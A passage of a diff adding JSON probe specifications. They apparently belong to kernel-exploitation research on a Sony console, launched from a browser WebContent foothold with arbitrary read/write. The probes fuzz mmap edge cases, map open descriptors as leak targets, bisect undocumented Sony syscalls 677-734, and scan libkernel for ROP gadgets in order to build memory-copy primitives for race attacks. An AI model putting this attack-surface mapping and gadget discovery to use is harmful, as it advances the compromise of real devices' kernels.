+   "name": "P14_mmap_edges",
+   "rank": 42,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "mmap/munmap edge args: huge length, PROT_EXEC, MAP_FIXED at user-high and kernel-ish addresses. Tests the userland/kernel address boundary and MAP_FIXED validation.",
+   "spec": {
+    "calls": [
+     {
+      "group": "anon",
+      "sys": 477,
+      "args": [
+       0,
+       65536,
+       3,
+       "0x1002",
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "exec",
+      "sys": 477,
+      "args": [
+       0,
+       4096,
+       7,
+       "0x1002",
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "huge",
+      "sys": 477,
+      "args": [
+       0,
+       "0x100000000",
+       3,
+       "0x1002",
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "fixed_hi",
+      "sys": 477,
+      "args": [
+       "0x100000000",
+       4096,
+       3,
+       "0x1012",
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "fixed_kern",
+      "sys": 477,
+      "args": [
+       "0xffffffff80000000",
+       4096,
+       3,
+       "0x1012",
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "unmap_kern",
+      "sys": 73,
+      "args": [
+       "0xffffffff80000000",
+       4096
+      ]
+     },
+     {
+      "group": "unmap_zero",
+      "sys": 73,
+      "args": [
+       0,
+       4096
+      ]
+     },
+     {
+      "group": "unmap_huge",
+      "sys": 73,
+      "args": [
+       0,
+       "0x100000000"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P15_sig_surface",
+   "rank": 30,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "sigprocmask/sigaltstack/sigaction/setitimer with zeroed args. Maps signal-path reachability; signal frames are a known kernel stack/UAF surface.",
+   "spec": {
+    "calls": [
+     {
+      "group": "sigprocmask",
+      "sys": 340,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "sigaltstack",
+      "sys": 53,
+      "args": [
+       0,
+       0
+      ]
+     },
+     {
+      "group": "sigaction",
+      "sys": 416,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "setitimer",
+      "sys": 83,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P01_fd_map",
+   "rank": 22,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "fcntl(F_GETFL) on fd 0..12. Maps inherited/open descriptors. A live kernel-backed fd here is a corruption/leak target.",
+   "spec": {
+    "calls": [
+     {
+      "group": "fd0",
+      "sys": 92,
+      "args": [
+       0,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd1",
+      "sys": 92,
+      "args": [
+       1,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd2",
+      "sys": 92,
+      "args": [
+       2,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd3",
+      "sys": 92,
+      "args": [
+       3,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd4",
+      "sys": 92,
+      "args": [
+       4,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd5",
+      "sys": 92,
+      "args": [
+       5,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd6",
+      "sys": 92,
+      "args": [
+       6,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd7",
+      "sys": 92,
+      "args": [
+       7,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd8",
+      "sys": 92,
+      "args": [
+       8,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd9",
+      "sys": 92,
+      "args": [
+       9,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd10",
+      "sys": 92,
+      "args": [
+       10,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd11",
+      "sys": 92,
+      "args": [
+       11,
+       3,
+       0
+      ]
+     },
+     {
+      "group": "fd12",
+      "sys": 92,
+      "args": [
+       12,
+       3,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P35_sony_survey",
+   "rank": 138,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s677",
+      "sys": 677,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s678",
+      "sys": 678,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s679",
+      "sys": 679,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s680",
+      "sys": 680,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s681",
+      "sys": 681,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s682",
+      "sys": 682,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s683",
+      "sys": 683,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s684",
+      "sys": 684,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s685",
+      "sys": 685,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s686",
+      "sys": 686,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s687",
+      "sys": 687,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s688",
+      "sys": 688,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s689",
+      "sys": 689,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s690",
+      "sys": 690,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s691",
+      "sys": 691,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s692",
+      "sys": 692,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s693",
+      "sys": 693,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s694",
+      "sys": 694,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s695",
+      "sys": 695,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s696",
+      "sys": 696,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s697",
+      "sys": 697,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s698",
+      "sys": 698,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s699",
+      "sys": 699,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s700",
+      "sys": 700,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s701",
+      "sys": 701,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s702",
+      "sys": 702,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s703",
+      "sys": 703,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s704",
+      "sys": 704,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s705",
+      "sys": 705,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s706",
+      "sys": 706,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s707",
+      "sys": 707,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s708",
+      "sys": 708,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s709",
+      "sys": 709,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s710",
+      "sys": 710,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s711",
+      "sys": 711,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s712",
+      "sys": 712,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s713",
+      "sys": 713,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s714",
+      "sys": 714,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s715",
+      "sys": 715,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s716",
+      "sys": 716,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s717",
+      "sys": 717,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s718",
+      "sys": 718,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s719",
+      "sys": 719,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s720",
+      "sys": 720,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s721",
+      "sys": 721,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s722",
+      "sys": 722,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s723",
+      "sys": 723,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s724",
+      "sys": 724,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s725",
+      "sys": 725,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s726",
+      "sys": 726,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s727",
+      "sys": 727,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s728",
+      "sys": 728,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s729",
+      "sys": 729,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s730",
+      "sys": 730,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s731",
+      "sys": 731,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s732",
+      "sys": 732,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s733",
+      "sys": 733,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s734",
+      "sys": 734,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Survey of the Sony-specific sysent range 677-734 (58 numbers, previously untested per the corpus's 139a). Every call is made with zero args; every return is dumped as PROBE_CALL group=sNNN. Nonzero returns reveal live handlers; a panic identifies the first dangerous number (bisect afterwards). This is the unexplored kernel surface now that the device pager, SHM races and thr_create are closed."
+  },
+  {
+   "name": "P44_gadget_scan",
+   "rank": 200,
+   "probe": "gadget_scan",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Runtime gadget discovery. The probe runs as JS in WebContent with ARW available, so it reads 64 KB of libkernel text at the base derived from syscall_wrapper-lk_close-7 and searches for `mov rax,[rdi]; ret` (48 8b 07 c3). Dump: hits, first address, libkernel base, bytes read. hits>0 => we can add load gadgets at runtime and build memcpy-like flows (unlocks id/fd-driven races). 0xbad => text is XOM/unreadable (message in buffer)."
+  },
+  {
+   "name": "P36_sony_677_696",
+   "rank": 137,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s677",
+      "sys": 677,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s678",
+      "sys": 678,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s679",
+      "sys": 679,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s680",
+      "sys": 680,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s681",
+      "sys": 681,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s682",
+      "sys": 682,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s683",
+      "sys": 683,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s684",
+      "sys": 684,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s685",
+      "sys": 685,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s686",
+      "sys": 686,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s687",
+      "sys": 687,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s688",
+      "sys": 688,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s689",
+      "sys": 689,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s690",
+      "sys": 690,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s691",
+      "sys": 691,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s692",
+      "sys": 692,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s693",
+      "sys": 693,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s694",
+      "sys": 694,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s695",
+      "sys": 695,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s696",
+      "sys": 696,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect slice 677-696 of the Sony sysent survey (P35 hung somewhere in 677-734). Zero args, every return dumped per group. A hang narrows the blocking syscall to this slice; a return gives the full return table for it."
+  },
+  {
+   "name": "P41_sony_uptr",
+   "rank": 135,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s677",
+      "sys": 677,
+      "args": [
+       "@bufx:b677:64",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677"
+      ]
+     },
+     {
+      "group": "s678",
+      "sys": 678,
+      "args": [
+       "@bufx:b678:64",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678"
+      ]
+     },
+     {
+      "group": "s679",
+      "sys": 679,
+      "args": [
+       "@bufx:b679:64",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679"
+      ]
+     },
+     {
+      "group": "s680",
+      "sys": 680,
+      "args": [
+       "@bufx:b680:64",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680"
+      ]
+     },
+     {
+      "group": "s681",
+      "sys": 681,
+      "args": [
+       "@bufx:b681:64",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681"
+      ]
+     },
+     {
+      "group": "s682",
+      "sys": 682,
+      "args": [
+       "@bufx:b682:64",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682"
+      ]
+     },
+     {
+      "group": "s683",
+      "sys": 683,
+      "args": [
+       "@bufx:b683:64",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683"
+      ]
+     },
+     {
+      "group": "s684",
+      "sys": 684,
+      "args": [
+       "@bufx:b684:64",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684"
+      ]
+     },
+     {
+      "group": "s685",
+      "sys": 685,
+      "args": [
+       "@bufx:b685:64",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685"
+      ]
+     },
+     {
+      "group": "s686",
+      "sys": 686,
+      "args": [
+       "@bufx:b686:64",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686"
+      ]
+     }
+    ]
+   },
+   "note": "Sony syscalls 677-686 called with a VALID writable user buffer (0xAA-filled, 0x40) in every argument. Zero args gave all -1, so this shape asks whether any handler treats an arg as a struct pointer and fills it. Each buffer is dumped: any byte that is no longer 0xAA is kernel-written data (a leak or a handle table). Safe: no kernel pointers are passed, so the worst case is a return value."
+  },
+  {
+   "name": "P42_sony_uptr_677_681",
+   "rank": 134,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s677",
+      "sys": 677,
+      "args": [
+       "@bufx:b677:64",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677",
+       "@ref:b677"
+      ]
+     },
+     {
+      "group": "s678",
+      "sys": 678,
+      "args": [
+       "@bufx:b678:64",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678",
+       "@ref:b678"
+      ]
+     },
+     {
+      "group": "s679",
+      "sys": 679,
+      "args": [
+       "@bufx:b679:64",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679",
+       "@ref:b679"
+      ]
+     },
+     {
+      "group": "s680",
+      "sys": 680,
+      "args": [
+       "@bufx:b680:64",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680",
+       "@ref:b680"
+      ]
+     },
+     {
+      "group": "s681",
+      "sys": 681,
+      "args": [
+       "@bufx:b681:64",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681",
+       "@ref:b681"
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of P41 (Sony 677-686 with a valid writable buffer in every arg hung). Range 677-681. If it hangs, the culprit is in this slice; if it returns, the dumped buffers show which handlers wrote data."
+  },
+  {
+   "name": "P43_sony_uptr_682_686",
+   "rank": 133,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s682",
+      "sys": 682,
+      "args": [
+       "@bufx:b682:64",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682",
+       "@ref:b682"
+      ]
+     },
+     {
+      "group": "s683",
+      "sys": 683,
+      "args": [
+       "@bufx:b683:64",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683",
+       "@ref:b683"
+      ]
+     },
+     {
+      "group": "s684",
+      "sys": 684,
+      "args": [
+       "@bufx:b684:64",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684",
+       "@ref:b684"
+      ]
+     },
+     {
+      "group": "s685",
+      "sys": 685,
+      "args": [
+       "@bufx:b685:64",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685",
+       "@ref:b685"
+      ]
+     },
+     {
+      "group": "s686",
+      "sys": 686,
+      "args": [
+       "@bufx:b686:64",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686",
+       "@ref:b686"
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of P41 (Sony 677-686 with a valid writable buffer in every arg hung). Range 682-686. If it hangs, the culprit is in this slice; if it returns, the dumped buffers show which handlers wrote data."
+  },
+  {
+   "name": "P39_sony_677_686",
+   "rank": 136,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s677",
+      "sys": 677,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s678",
+      "sys": 678,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s679",
+      "sys": 679,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s680",
+      "sys": 680,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s681",
+      "sys": 681,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s682",
+      "sys": 682,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s683",
+      "sys": 683,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s684",
+      "sys": 684,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s685",
+      "sys": 685,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s686",
+      "sys": 686,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect slice 677-686 of the Sony sysent survey; P36 (677-696) hung."
+  },
+  {
+   "name": "P40_sony_687_696",
+   "rank": 135,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s687",
+      "sys": 687,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s688",
+      "sys": 688,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s689",
+      "sys": 689,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s690",
+      "sys": 690,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s691",
+      "sys": 691,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s692",
+      "sys": 692,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s693",
+      "sys": 693,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s694",
+      "sys": 694,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s695",
+      "sys": 695,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s696",
+      "sys": 696,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect slice 687-696 of the Sony sysent survey; P36 (677-696) hung."
+  },
+  {
+   "name": "P37_sony_697_715",
+   "rank": 136,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s697",
+      "sys": 697,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s698",
+      "sys": 698,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s699",
+      "sys": 699,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s700",
+      "sys": 700,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s701",
+      "sys": 701,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s702",
+      "sys": 702,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s703",
+      "sys": 703,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s704",
+      "sys": 704,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s705",
+      "sys": 705,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s706",
+      "sys": 706,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s707",
+      "sys": 707,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s708",
+      "sys": 708,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s709",
+      "sys": 709,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s710",
+      "sys": 710,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s711",
+      "sys": 711,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s712",
+      "sys": 712,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s713",
+      "sys": 713,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s714",
+      "sys": 714,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s715",
+      "sys": 715,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect slice 697-715 of the Sony sysent survey (P35 hung somewhere in 677-734). Zero args, every return dumped per group. A hang narrows the blocking syscall to this slice; a return gives the full return table for it."
+  },
+  {
+   "name": "P38_sony_716_734",
+   "rank": 135,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s716",
+      "sys": 716,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s717",
+      "sys": 717,
+      "args": [
+       0,
+       0,
+       0,
+       0,
